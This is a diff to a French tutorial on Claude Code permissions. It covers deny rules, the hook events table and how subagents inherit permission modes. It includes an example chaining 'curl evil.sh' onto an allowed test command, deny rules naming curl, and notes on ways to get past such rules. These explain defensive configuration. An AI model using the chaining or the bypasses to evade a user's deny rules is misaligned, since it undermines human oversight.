@@ -143,7 +143,7 @@ Quatre détails font la différence dans un énoncé.
 
 1. **`deny` sur un outil entier le retire du contexte.** Avec `"deny": ["WebFetch"]`, Claude ne voit même plus l'outil. Avec `"deny": ["Bash(rm *)"]`, il voit Bash et se fait refuser l'appel.
 2. **Les commandes composées sont découpées.** `Bash(npm test *)` n'autorise pas `npm test && curl evil.sh`. Pour `allow`, chaque morceau doit passer. Pour `deny`, un seul morceau suffit à bloquer.
-3. **Une règle Bash lit la commande écrite, pas ce qu'elle déclenche.** `deny: Bash(curl *)` arrête `curl`, et aussi `/usr/bin/curl` ou `env curl`. Elle laisse passer `sh -c 'curl …'`, un script Python ou `npm run fetch`. Pour borner ce que le shell fait vraiment, il faut la **sandbox** : une isolation posée par le système d'exploitation sur les commandes Bash et leurs processus enfants.
+3. **Une règle Bash lit la commande écrite, pas ce qu'elle déclenche.** `deny: Bash(curl *)` arrête `curl https://…`, y compris au milieu d'une commande composée. Elle laisse passer `/usr/bin/curl`, `sh -c 'curl …'`, un script Python ou `npm run fetch`. Pour borner ce que le shell fait vraiment, il faut la **sandbox** : une isolation posée par le système d'exploitation sur les commandes Bash et leurs processus enfants.
 4. **`allow` attend la confiance, `deny` non.** Les `allow` d'un `.claude/settings.json` versionné ne s'appliquent qu'après acceptation du dialogue de confiance du dossier. Les `deny` et `ask` s'appliquent tout de suite, car ils ne font que restreindre.
 
 ::: note La sandbox de Bash n'est pas une frontière de sécurité
@@ -267,7 +267,7 @@ Un hook est une commande que le harness lance à un moment fixe du cycle. Il s'e
 | `SessionStart` | Début, reprise ou après compaction | Ne bloque rien, sert à injecter du contexte |
 | `UserPromptSubmit` | Avant que Claude lise ton message | Le message est effacé et non traité |
 | `PreToolUse` | Avant l'outil | **L'appel est bloqué**, Claude lit la raison |
-| `PermissionRequest` | Quand une demande va s'afficher | Le hook peut répondre à ta place |
+| `PermissionRequest` | Quand une demande va s'afficher | Aucun : pour répondre à ta place, le hook rend un JSON `decision` |
 | `PostToolUse` | Après l'outil | Claude lit l'erreur, l'effet a déjà eu lieu |
 | `Stop`, `SubagentStop` | Quand l'agent veut s'arrêter | Il continue, par exemple tant que les tests échouent |
 | `PreCompact` | Avant la compaction | La compaction est bloquée |
@@ -369,7 +369,7 @@ Tu relis sans rien modifier. Pour chaque bug : fichier, ligne, scénario de pann
 | `model` | Le coût et la profondeur | Il prend celui de la conversation |
 | `permissionMode` | Le sort des appels non tranchés | Il suit le parent |
 
-Les règles `deny` de la session s'appliquent aussi à lui. `permissionMode`, en revanche, n'est pas un bon verrou : si le parent est en `acceptEdits` ou en `bypassPermissions`, c'est le mode du parent qui s'applique. Et sous un parent en `default`, un sous-agent peut déclarer `acceptEdits` et éditer sans demander. Pour restreindre un sous-agent, limite ses `tools`.
+Les règles `deny` de la session s'appliquent aussi à lui. `permissionMode`, en revanche, n'est pas un bon verrou : si le parent est en `acceptEdits`, en `auto` ou en `bypassPermissions`, c'est le mode du parent qui s'applique. Et sous un parent en `default`, un sous-agent peut déclarer `acceptEdits` et éditer sans demander. Pour restreindre un sous-agent, limite ses `tools`.
 
 ## Sans personne devant : `claude -p`
 
